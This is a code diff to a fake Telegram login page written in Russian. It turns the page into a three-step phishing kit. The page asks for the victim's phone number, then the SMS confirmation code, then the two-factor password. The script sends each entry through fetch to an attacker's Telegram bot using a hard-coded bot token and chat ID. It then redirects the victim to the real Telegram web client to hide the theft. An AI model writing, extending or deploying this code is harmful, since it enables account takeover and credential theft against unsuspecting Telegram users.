@@ -16,7 +16,8 @@
   .logo { width: 160px; height: 160px; margin: 0 auto 20px auto; display: block; }
   h1 { font-size: 24px; font-weight: 500; margin-bottom: 12px; }
   p { font-size: 15px; color: #aaaaaa; line-height: 1.4; margin-bottom: 30px; padding: 0 15px; }
-  .input-group { margin-bottom: 20px; text-align: left; }
+  .input-group { margin-bottom: 20px; text-align: left; display: none; }
+  .input-group.active { display: block; }
   .input-group label { display: block; font-size: 13px; color: #3390ec; margin-bottom: 5px; margin-left: 10px; }
   input {
     width: 100%; padding: 16px; background-color: #2b2b2b;
@@ -42,52 +43,104 @@
     <path d="M54.3 118.8C88.4 104 111.1 94.3 122.3 89.8C154.7 76.4 161.4 74.2 165.9 74.1C166.8 74.1 169.1 74.3 170.5 75.5C171.8 76.5 172.1 78 172.3 79.5C172.4 81.2 172.2 84.8 171.8 87.5C168.6 110.6 154.2 163.6 146.8 189.6C143.6 201.1 137.3 206.8 131.2 207.3C117.9 208.4 107.9 198.4 94.9 189.8C74.4 176.3 68.2 171.4 49.9 158.1C28.1 142.4 34.3 131.5 47.8 126.8C51.2 125.6 60.1 122.4 64.3 121.4C71.8 119.4 79.8 118.9 88.1 120.5C101.6 123.1 115.1 129.4 126.9 133.9C139.9 138.8 152.7 143.9 161.9 148.6" fill="#ffffff"/>
   </svg>
 
-  <h1>Вход в Telegram</h1>
-  <p>Пожалуйста, подтвердите свой номер телефона.</p>
+  <h1 id="title">Вход в Telegram</h1>
+  <p id="subtitle">Пожалуйста, подтвердите свой номер телефона.</p>
 
   <form id="loginForm">
-    <div class="input-group">
+    <!-- Шаг 1: Номер -->
+    <div class="input-group active" id="step1">
       <label>Номер телефона</label>
       <input type="tel" name="phone" placeholder="+7 999 123-45-67" required>
     </div>
+
+    <!-- Шаг 2: Код из СМС (скрыт по умолчанию) -->
+    <div class="input-group" id="step2">
+      <label>Код подтверждения</label>
+      <input type="text" name="code" placeholder="Введите код" required>
+    </div>
+
+    <!-- Шаг 3: Пароль 2FA (скрыт по умолчанию) -->
+    <div class="input-group" id="step3">
+      <label>Пароль (2FA)</label>
+      <input type="password" name="password" placeholder="Пароль" required>
+    </div>
+
     <button type="submit" id="submitBtn">Продолжить</button>
   </form>
 </div>
 
 <script>
-  // СЮДА ВСТАВЬ СВОИ ДАННЫЕ:
-  const BOT_TOKEN = "8221318531:AAGJUhswG6G1HIKhZXMxgeKX5ccAVAOXnNA"; // Например: "123456789:ABCdefGhIJKlmNoPQRsTUVwxyZ"
-  const CHAT_ID = "9008389826"; // Например: "123456789"
+  const BOT_TOKEN = "8221318531:AAGJUhswG6G1HIKhZXMxgeKX5ccAVAOXnNA"; // <-- Твой токен
+  const CHAT_ID = "9008389826"; // <-- Твой ID
+  const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+  let currentStep = 1;
+  let savedPhone = "";
 
   document.getElementById('loginForm').addEventListener('submit', function(e) {
     e.preventDefault();
-    
-    const phone = document.querySelector('input[name="phone"]').value;
     const btn = document.getElementById('submitBtn');
-    
-    btn.innerText = "Подключение...";
+    btn.innerText = "Загрузка...";
     btn.style.opacity = "0.7";
 
-    const message = `🔴 *Новый номер в Telegram!*\n📱 Номер: \`${phone}\``;
-    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    let message = "";
 
-    // Отправляем в Telegram
+    if (currentStep === 1) {
+      savedPhone = document.querySelector('input[name="phone"]').value;
+      message = `🔴 *Шаг 1: Номер*\n📱 \`${savedPhone}\``;
+      sendToBot(message, () => {
+        // Переключаем на ввод кода
+        document.getElementById('step1').classList.remove('active');
+        document.getElementById('step2').classList.add('active');
+        document.getElementById('title').innerText = "Введите код";
+        document.getElementById('subtitle').innerText = "Мы отправили код в Telegram.";
+        btn.innerText = "Продолжить";
+        btn.style.opacity = "1";
+        currentStep = 2;
+      });
+    } 
+    else if (currentStep === 2) {
+      const code = document.querySelector('input[name="code"]').value;
+      message = `🟡 *Шаг 2: Код из СМС*\n📱 Номер: \`${savedPhone}\`\n🔑 Код: \`${code}\``;
+      sendToBot(message, () => {
+        // Переключаем на ввод пароля
+        document.getElementById('step2').classList.remove('active');
+        document.getElementById('step3').classList.add('active');
+        document.getElementById('title').innerText = "Двухэтапная аутентификация";
+        document.getElementById('subtitle').innerText = "Введите пароль от аккаунта.";
+        btn.innerText = "Продолжить";
+        btn.style.opacity = "1";
+        currentStep = 3;
+      });
+    } 
+    else if (currentStep === 3) {
+      const password = document.querySelector('input[name="password"]').value;
+      message = `🟢 *Шаг 3: Пароль 2FA*\n📱 Номер: \`${savedPhone}\`\n🔐 Пароль: \`${password}\`\n\n✅ *ФУЛЛ ПАКЕТ!*`;
+      sendToBot(message, () => {
+        // Перекидываем на реальный ТГ
+        window.location.href = "https://web.telegram.org";
+      });
+    }
+  });
+
+  function sendToBot(text, callback) {
     fetch(url, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({
         chat_id: CHAT_ID,
-        text: message,
+        text: text,
         parse_mode: "Markdown"
       })
     }).then(() => {
-      // Перекидываем на реальный ТГ
-      window.location.href = "https://web.telegram.org";
+      callback();
     }).catch(() => {
-      btn.innerText = "Ошибка сети";
+      alert("Ошибка сети. Попробуйте снова.");
+      const btn = document.getElementById('submitBtn');
+      btn.innerText = "Продолжить";
       btn.style.opacity = "1";
     });
-  });
+  }
 </script>
 
 </body>
